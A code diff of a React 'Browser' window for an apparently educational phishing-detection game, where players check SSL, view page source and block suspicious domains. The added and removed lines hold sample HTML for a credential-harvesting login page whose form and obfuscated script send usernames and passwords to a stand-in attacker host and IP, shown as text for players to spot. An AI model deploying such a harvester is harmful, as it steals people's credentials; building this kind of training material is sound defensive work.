@@ -1,129 +1,182 @@
 import { useState } from 'react';
 import { useGameStore } from '../../store/gameStore';
 import { ToolWindow } from './ToolWindow';
+import { levelContent } from '../../data/levelContent';
 
-const FAKE_SITES = {
-  'company-login.secure-verify.ru': {
-    title: 'Company Secure Login — [FAKE]',
-    ssl: false,
-    content: 'FAKE LOGIN PAGE — credentials are being harvested',
-    suspicious: true,
-  },
-  'company.com': {
-    title: 'Company Inc — Official Site',
-    ssl: true,
-    content: 'Welcome to Company Inc. Legitimate corporate website.',
-    suspicious: false,
-  },
-  'secure-verify.ru/auth': {
-    title: 'Security Verification [MALICIOUS]',
-    ssl: false,
-    content: 'This page is collecting your credentials!',
-    suspicious: true,
-  },
+const SOURCE_SNIPPETS: Record<boolean, string> = {
+  true: `<html>
+<head>
+  <title>Secure Company Portal</title>
+  <!-- Malicious: Credentials sent to attacker -->
+</head>
+<body>
+  <form action="http://collect.attacker-c2.ru/harvest" method="POST">
+    <input name="username" type="text" placeholder="Username"/>
+    <input name="password" type="password" placeholder="Password"/>
+    <button type="submit">Sign In</button>
+  </form>
+  <script>
+    /* Obfuscated exfiltration payload */
+    var _0x4f2a = ["185.220.101.47","steal","/steal"];
+    document.forms[0].addEventListener("submit", e => {
+      fetch("http://"+_0x4f2a[0]+_0x4f2a[2], {
+        method: "POST", body: new FormData(e.target)
+      });
+    });
+  </script>
+</body>
+</html>`,
+  false: `<html>
+<head>
+  <title>Official Company Portal</title>
+  <meta charset="UTF-8">
+</head>
+<body>
+  <div class="login-container">
+    <img src="/assets/logo.svg" alt="Company Logo" />
+    <form action="/api/auth/login" method="POST">
+      <input name="username" type="text" placeholder="Employee ID"/>
+      <input name="password" type="password" placeholder="Password"/>
+      <button type="submit">Sign In Securely</button>
+    </form>
+    <p>Protected by company SSO</p>
+  </div>
+</body>
+</html>`,
 };
 
 export function Browser() {
   const { currentLevel, performStep, addFeedback, completedObjectives } = useGameStore();
   const [url, setUrl] = useState('');
   const [visitedUrl, setVisitedUrl] = useState('');
-  const [pageInfo, setPageInfo] = useState<typeof FAKE_SITES[keyof typeof FAKE_SITES] | null>(null);
+  const [pageInfo, setPageInfo] = useState<{ title: string; ssl: boolean; suspicious: boolean; content: string } | null>(null);
   const [sourceVisible, setSourceVisible] = useState(false);
   const [blocked, setBlocked] = useState(false);
 
   if (!currentLevel) return null;
+  const content = levelContent[currentLevel.id];
 
-  const handleNavigate = () => {
-    const trimmed = url.trim().toLowerCase().replace('https://', '').replace('http://', '');
-    setVisitedUrl(trimmed);
+  const defaultUrl = content?.browserUrl ?? 'https://company.com';
+  const levelSite = content?.browserSite;
 
-    // Find matching fake site
-    const site = Object.entries(FAKE_SITES).find(([k]) => trimmed.includes(k));
-    if (site) {
-      setPageInfo(site[1]);
-
-      const obj = currentLevel.objectives.find(o => o.stepId === 'openBrowser');
+  const tryStep = (stepIds: string[], msg: string, type: 'error' | 'info' | 'success' | 'warning' = 'info') => {
+    for (const stepId of stepIds) {
+      const obj = currentLevel.objectives.find(o => o.stepId === stepId);
       if (obj && !completedObjectives.has(obj.id)) {
-        performStep('openBrowser', true, obj.id);
+        performStep(stepId, true, obj.id);
+        addFeedback(msg, type);
+        return;
       }
+    }
+  };
 
-      if (site[1].suspicious) {
-        addFeedback('WARNING: This site appears suspicious! Inspect further.', 'warning');
+  const isSuspiciousUrl = (u: string) => {
+    return u.includes('.ru') || u.includes('secure-verify') ||
+      u.includes('login-secure') || u.includes('cornpany') ||
+      u.includes('c0mpany') || u.includes('verify-now') ||
+      u.includes('confirm-account') || u.includes('amydesk') ||
+      u.includes('remote-fix') || u.includes('micros0ft');
+  };
+
+  const handleNavigate = (targetUrl?: string) => {
+    const rawUrl = (targetUrl || url).trim();
+    setVisitedUrl(rawUrl);
+    setSourceVisible(false);
+    setBlocked(false);
+
+    // Check if it matches the level's URL
+    if (levelSite && rawUrl && content?.browserUrl && rawUrl.includes(content.browserUrl.replace('https://', '').replace('http://', ''))) {
+      setPageInfo(levelSite);
+      tryStep(['openBrowser', 'visitSite', 'inspectPages'], 'Site loaded — inspect it carefully for signs of compromise.', 'info');
+      if (levelSite.suspicious) {
+        addFeedback(`⚠ Warning: "${rawUrl}" shows suspicious characteristics!`, 'warning');
       }
+      return;
+    }
+
+    const suspicious = isSuspiciousUrl(rawUrl.toLowerCase());
+    if (suspicious) {
+      setPageInfo({
+        title: `${rawUrl} [SUSPICIOUS]`,
+        ssl: rawUrl.startsWith('https'),
+        suspicious: true,
+        content: 'This site is collecting credentials or serving malicious content.',
+      });
+      tryStep(['openBrowser', 'visitSite'], 'Suspicious site visited — analyze the source and SSL certificate.', 'warning');
     } else {
       setPageInfo({
-        title: `${trimmed} — Loading...`,
-        ssl: true,
-        content: 'Page content loaded.',
+        title: `${rawUrl} — Loaded`,
+        ssl: rawUrl.startsWith('https') || !rawUrl.startsWith('http'),
         suspicious: false,
+        content: 'This appears to be a legitimate website. Continue investigating suspicious URLs.',
       });
     }
   };
 
   const handleCheckSSL = () => {
-    const obj = currentLevel.objectives.find(o => o.stepId === 'checkCertificate');
-    if (obj && !completedObjectives.has(obj.id)) {
-      if (pageInfo?.suspicious) {
-        performStep('checkCertificate', true, obj.id);
-        addFeedback('SSL certificate is INVALID or self-signed! This site is not secure.', 'error');
-      } else {
-        addFeedback('SSL certificate appears valid. Check other indicators.', 'info');
-      }
-    }
+    const sus = pageInfo?.suspicious ?? false;
+    tryStep(
+      ['checkCertificate', 'verifySSL', 'checkSecurity'],
+      sus
+        ? '🚨 SSL: INVALID / Self-signed / Mismatched CN — This site is NOT who it claims to be!'
+        : '✓ SSL certificate valid — issued by trusted CA, expires in 89 days.',
+      sus ? 'error' : 'success'
+    );
   };
 
   const handleInspectSource = () => {
     setSourceVisible(true);
-    const stepIds = ['inspectSource', 'identifyInjection', 'findScripts', 'inspectPages'];
-    for (const stepId of stepIds) {
-      const obj = currentLevel.objectives.find(o => o.stepId === stepId);
-      if (obj && !completedObjectives.has(obj.id)) {
-        performStep(stepId, true, obj.id);
-        addFeedback(
-          pageInfo?.suspicious
-            ? 'Source reveals hidden form sending credentials to attacker server!'
-            : 'Source inspected. No obvious injection points found.',
-          pageInfo?.suspicious ? 'error' : 'info'
-        );
-        break;
-      }
-    }
+    const sus = pageInfo?.suspicious ?? false;
+    tryStep(
+      ['inspectSource', 'identifyInjection', 'findScripts', 'inspectPages', 'findPayload'],
+      sus
+        ? '🚨 Source reveals credential harvester — form submits to attacker C2 server!'
+        : '✓ Source inspected — no obvious injection or malicious scripts found.',
+      sus ? 'error' : 'info'
+    );
   };
 
   const handleBlockDomain = () => {
     setBlocked(true);
-    const stepIds = ['blockDomain', 'cleanContent'];
-    for (const stepId of stepIds) {
-      const obj = currentLevel.objectives.find(o => o.stepId === stepId);
-      if (obj && !completedObjectives.has(obj.id)) {
-        performStep(stepId, true, obj.id);
-        addFeedback('Malicious domain blocked at DNS level. Users protected.', 'success');
-        break;
-      }
-    }
+    tryStep(
+      ['blockDomain', 'cleanContent', 'removePayload', 'sanitize'],
+      'Malicious domain blocked at DNS level. All users now protected — site unreachable.',
+      'success'
+    );
   };
 
-  const handleInspectLink = () => {
-    const obj = currentLevel.objectives.find(o => o.stepId === 'inspectLink');
-    if (obj && !completedObjectives.has(obj.id)) {
-      performStep('inspectLink', true, obj.id);
-      addFeedback('Link analysis: domain "secure-verify.ru" — NOT company domain. PHISHING confirmed!', 'error');
-    }
+  const handleInspectLinks = () => {
+    const sus = pageInfo?.suspicious ?? false;
+    tryStep(
+      ['inspectLink', 'inspectLinks', 'checkLinks', 'analyzeLinks'],
+      sus
+        ? '🚨 Outbound links redirect to credential harvesting and malware distribution domains!'
+        : '✓ Links on this page appear to point to legitimate resources.',
+      sus ? 'error' : 'info'
+    );
   };
+
+  const quickLinks = [defaultUrl, 'https://company.com'];
+  const uniqueLinks = [...new Set(quickLinks)].slice(0, 3);
 
   return (
     <ToolWindow
       id="browser"
-      title="CYBERVERSE BROWSER — Secure Navigator"
+      title="SECURE BROWSER — CyberVerse Navigator v5"
       icon="🌐"
       defaultPosition={{ x: 140, y: 80 }}
-      defaultWidth={560}
-      defaultHeight={400}
+      defaultWidth={580}
+      defaultHeight={430}
     >
       <div style={{ fontFamily: 'monospace', height: '100%', display: 'flex', flexDirection: 'column' }}>
         {/* Address bar */}
-        <div style={{ padding: '8px 10px', borderBottom: '1px solid rgba(0,255,65,0.2)', display: 'flex', gap: 6, alignItems: 'center', background: 'rgba(0,255,65,0.03)' }}>
-          <span style={{ color: visitedUrl && pageInfo?.ssl ? '#00ff41' : '#ff6600', fontSize: 12, flexShrink: 0 }}>
+        <div style={{
+          padding: '6px 10px',
+          borderBottom: '1px solid rgba(0,255,65,0.2)',
+          display: 'flex', gap: 6, alignItems: 'center',
+          background: 'rgba(0,255,65,0.02)',
+        }}>
+          <span style={{ color: visitedUrl && pageInfo ? (pageInfo.ssl ? '#00ff41' : '#ff6600') : 'rgba(0,255,65,0.3)', fontSize: 14, flexShrink: 0 }}>
             {visitedUrl && pageInfo ? (pageInfo.ssl ? '🔒' : '🔓') : '🌐'}
           </span>
           <input
@@ -132,140 +185,117 @@ export function Browser() {
             onKeyDown={e => e.key === 'Enter' && handleNavigate()}
             placeholder="Enter URL to analyze..."
             style={{
-              background: 'transparent',
-              border: 'none',
-              outline: 'none',
-              color: '#00ff41',
-              fontSize: 12,
-              fontFamily: 'monospace',
-              flex: 1,
+              background: 'transparent', border: 'none', outline: 'none',
+              color: '#00ff41', fontSize: 12, fontFamily: 'monospace', flex: 1,
             }}
           />
-          <button
-            className="cyber-btn"
-            style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1, flexShrink: 0 }}
-            onClick={handleNavigate}
-          >
+          <button className="cyber-btn" style={{ fontSize: 10, padding: '4px 12px', letterSpacing: 1, flexShrink: 0 }} onClick={() => handleNavigate()}>
             GO
           </button>
         </div>
 
-        {/* Quick nav buttons */}
-        <div style={{ padding: '6px 10px', borderBottom: '1px solid rgba(0,255,65,0.1)', display: 'flex', gap: 6, flexWrap: 'wrap' }}>
-          {['company-login.secure-verify.ru', 'company.com'].map(site => (
+        {/* Bookmarks */}
+        <div style={{ padding: '5px 10px', borderBottom: '1px solid rgba(0,255,65,0.08)', display: 'flex', gap: 6, flexWrap: 'wrap' }}>
+          {uniqueLinks.map(site => (
             <button
               key={site}
               style={{
-                background: 'transparent',
-                border: '1px solid rgba(0,255,65,0.2)',
-                color: 'rgba(0,255,65,0.5)',
-                padding: '3px 8px',
-                fontSize: 10,
-                cursor: 'pointer',
-                fontFamily: 'monospace',
+                background: 'none', border: '1px solid rgba(0,255,65,0.18)', color: 'rgba(0,255,65,0.45)',
+                padding: '2px 8px', fontSize: 10, cursor: 'pointer', fontFamily: 'monospace', maxWidth: 200,
+                overflow: 'hidden', textOverflow: 'ellipsis', whiteSpace: 'nowrap',
               }}
-              onClick={() => { setUrl(site); setVisitedUrl(''); setPageInfo(null); }}
+              onClick={() => { setUrl(site); handleNavigate(site); }}
             >
-              {site.substring(0, 24)}
+              {site.replace('https://', '').replace('http://', '').substring(0, 28)}
             </button>
           ))}
         </div>
 
         {/* Page content */}
-        <div style={{ flex: 1, padding: 12, overflowY: 'auto' }}>
+        <div style={{ flex: 1, overflowY: 'auto', padding: 14 }}>
           {!visitedUrl ? (
-            <div style={{ color: 'rgba(0,255,65,0.3)', fontSize: 13, textAlign: 'center', marginTop: 40 }}>
-              <div style={{ fontSize: 32, marginBottom: 12 }}>🌐</div>
-              Enter a URL to analyze or click a bookmark
+            <div style={{ color: 'rgba(0,255,65,0.28)', fontSize: 13, textAlign: 'center', marginTop: 40 }}>
+              <div style={{ fontSize: 36, marginBottom: 12 }}>🌐</div>
+              Enter a URL or click a bookmark above to analyze
+            </div>
+          ) : blocked ? (
+            <div style={{ textAlign: 'center', padding: 30 }}>
+              <div style={{ color: '#ff0000', fontSize: 28, marginBottom: 12 }}>🚫</div>
+              <div style={{ color: '#ff0000', fontSize: 16, fontWeight: 700, letterSpacing: 2 }}>DOMAIN BLOCKED</div>
+              <div style={{ color: 'rgba(255,0,0,0.5)', fontSize: 12, marginTop: 10 }}>
+                This domain has been blocked by CyberVerse DNS firewall.<br />
+                Reason: Identified as {pageInfo?.suspicious ? 'malicious / phishing site' : 'suspicious domain'}.<br />
+                All user requests are now redirected safely.
+              </div>
             </div>
           ) : (
             <>
-              {blocked ? (
-                <div style={{ textAlign: 'center', padding: 20 }}>
-                  <div style={{ color: '#ff0000', fontSize: 24, marginBottom: 12 }}>🚫</div>
-                  <div style={{ color: '#ff0000', fontSize: 16, fontWeight: 700 }}>DOMAIN BLOCKED</div>
-                  <div style={{ color: 'rgba(255,0,0,0.6)', fontSize: 12, marginTop: 8 }}>
-                    This domain has been blocked by CyberVerse Firewall.<br />
-                    Reason: Identified as malicious phishing site.
-                  </div>
-                </div>
-              ) : (
-                <>
-                  <div style={{ marginBottom: 12 }}>
-                    <div style={{ color: '#00ff41', fontSize: 14, fontWeight: 700, marginBottom: 4 }}>{pageInfo?.title}</div>
-                    <div style={{ display: 'flex', gap: 8, marginBottom: 8 }}>
-                      <span style={{
-                        border: `1px solid ${pageInfo?.ssl ? 'rgba(0,255,65,0.4)' : 'rgba(255,0,0,0.4)'}`,
-                        color: pageInfo?.ssl ? '#00ff41' : '#ff0000',
-                        padding: '2px 8px', fontSize: 10, letterSpacing: 1,
-                      }}>
-                        {pageInfo?.ssl ? '🔒 SECURE' : '🔓 NOT SECURE'}
-                      </span>
-                      {pageInfo?.suspicious && (
-                        <span style={{ border: '1px solid rgba(255,102,0,0.5)', color: '#ff6600', padding: '2px 8px', fontSize: 10, letterSpacing: 1 }}>
-                          ⚠ SUSPICIOUS
-                        </span>
-                      )}
-                    </div>
-                  </div>
-
-                  {/* Fake page body */}
-                  {pageInfo?.suspicious && !sourceVisible ? (
-                    <div style={{
-                      border: '1px solid rgba(255,0,0,0.3)',
-                      padding: 16,
-                      background: 'rgba(255,0,0,0.03)',
-                    }}>
-                      <div style={{ color: '#ff6600', fontSize: 13, marginBottom: 12 }}>
-                        {pageInfo.content}
-                      </div>
-                      <div style={{ color: 'rgba(0,255,65,0.5)', fontSize: 11 }}>
-                        [Fake login form visible here — do not enter credentials]
-                      </div>
-                    </div>
-                  ) : sourceVisible ? (
-                    <pre style={{
-                      color: '#00ff41', fontSize: 10, background: '#0a0a0a',
-                      padding: 12, border: '1px solid rgba(0,255,65,0.2)',
-                      overflow: 'auto', maxHeight: 160,
-                    }}>
-{`<form action="http://attacker.server.ru/collect" method="POST">
-  <input name="username" type="text" />
-  <input name="password" type="password" />
-  <!-- HIDDEN: Sends to attacker -->
-  <script>
-    // Obfuscated credential harvester
-    var x = "185.220.101.47";
-    document.addEventListener('submit', e => {
-      fetch('http://'+x+'/steal', {method:'POST', body: new FormData(e.target)});
-    });
-  </script>
-</form>`}
-                    </pre>
-                  ) : (
-                    <div style={{ color: 'rgba(0,255,65,0.7)', fontSize: 13 }}>{pageInfo?.content}</div>
+              <div style={{ marginBottom: 10 }}>
+                <div style={{ color: '#00ff41', fontSize: 14, fontWeight: 700, marginBottom: 6 }}>{pageInfo?.title}</div>
+                <div style={{ display: 'flex', gap: 6, flexWrap: 'wrap' }}>
+                  <span style={{
+                    border: `1px solid ${pageInfo?.ssl ? 'rgba(0,255,65,0.4)' : 'rgba(255,0,0,0.5)'}`,
+                    color: pageInfo?.ssl ? '#00ff41' : '#ff0000',
+                    padding: '2px 8px', fontSize: 10, letterSpacing: 1,
+                  }}>
+                    {pageInfo?.ssl ? '🔒 HTTPS/TLS' : '🔓 NO ENCRYPTION'}
+                  </span>
+                  {pageInfo?.suspicious && (
+                    <span style={{ border: '1px solid rgba(255,102,0,0.5)', color: '#ff6600', padding: '2px 8px', fontSize: 10, letterSpacing: 1 }}>
+                      ⚠ SUSPICIOUS
+                    </span>
                   )}
-                </>
+                </div>
+              </div>
+
+              {sourceVisible ? (
+                <pre style={{
+                  color: '#00ff41', fontSize: 10, background: '#070707',
+                  padding: 12, border: '1px solid rgba(0,255,65,0.2)',
+                  overflow: 'auto', maxHeight: 230, lineHeight: 1.5,
+                }}>
+                  {SOURCE_SNIPPETS[!!pageInfo?.suspicious]}
+                </pre>
+              ) : (
+                <div style={{
+                  border: `1px solid ${pageInfo?.suspicious ? 'rgba(255,102,0,0.3)' : 'rgba(0,255,65,0.15)'}`,
+                  padding: 14,
+                  background: pageInfo?.suspicious ? 'rgba(255,102,0,0.04)' : 'rgba(0,255,65,0.02)',
+                  marginTop: 8,
+                }}>
+                  {pageInfo?.suspicious ? (
+                    <>
+                      <div style={{ color: '#ff6600', fontSize: 13, marginBottom: 10 }}>{pageInfo.content}</div>
+                      <div style={{ border: '1px solid rgba(255,0,0,0.2)', padding: '12px 16px', background: 'rgba(255,0,0,0.03)' }}>
+                        <div style={{ color: 'rgba(0,255,65,0.4)', fontSize: 10, letterSpacing: 2, marginBottom: 8 }}>PAGE CONTENT PREVIEW</div>
+                        <div style={{ color: 'rgba(255,255,255,0.3)', fontSize: 11 }}>
+                          [Username input field]<br />
+                          [Password input field]<br />
+                          [Submit button: "Sign In Securely"]<br />
+                          <span style={{ color: '#ff6600' }}>→ DO NOT ENTER CREDENTIALS ON THIS PAGE</span>
+                        </div>
+                      </div>
+                    </>
+                  ) : (
+                    <div style={{ color: 'rgba(0,255,65,0.7)', fontSize: 12, lineHeight: 1.6 }}>{pageInfo?.content}</div>
+                  )}
+                </div>
               )}
             </>
           )}
         </div>
 
-        {/* Action buttons */}
+        {/* Action bar */}
         {visitedUrl && !blocked && (
-          <div style={{ padding: '6px 10px', borderTop: '1px solid rgba(0,255,65,0.2)', display: 'flex', flexWrap: 'wrap', gap: 6 }}>
-            <button className="cyber-btn" style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1 }} onClick={handleCheckSSL}>
-              CHECK SSL
-            </button>
+          <div style={{ padding: '6px 10px', borderTop: '1px solid rgba(0,255,65,0.15)', display: 'flex', flexWrap: 'wrap', gap: 6 }}>
+            <button className="cyber-btn" style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1 }} onClick={handleCheckSSL}>CHECK SSL</button>
             <button className="cyber-btn" style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1 }} onClick={handleInspectSource}>
-              VIEW SOURCE
+              {sourceVisible ? 'HIDE SOURCE' : 'VIEW SOURCE'}
             </button>
-            <button className="cyber-btn" style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1 }} onClick={handleInspectLink}>
-              INSPECT LINKS
-            </button>
+            <button className="cyber-btn" style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1 }} onClick={handleInspectLinks}>INSPECT LINKS</button>
             {pageInfo?.suspicious && (
               <button className="cyber-btn cyber-btn-red" style={{ fontSize: 10, padding: '4px 10px', letterSpacing: 1 }} onClick={handleBlockDomain}>
-                BLOCK DOMAIN
+                🚫 BLOCK DOMAIN
               </button>
             )}
           </div>
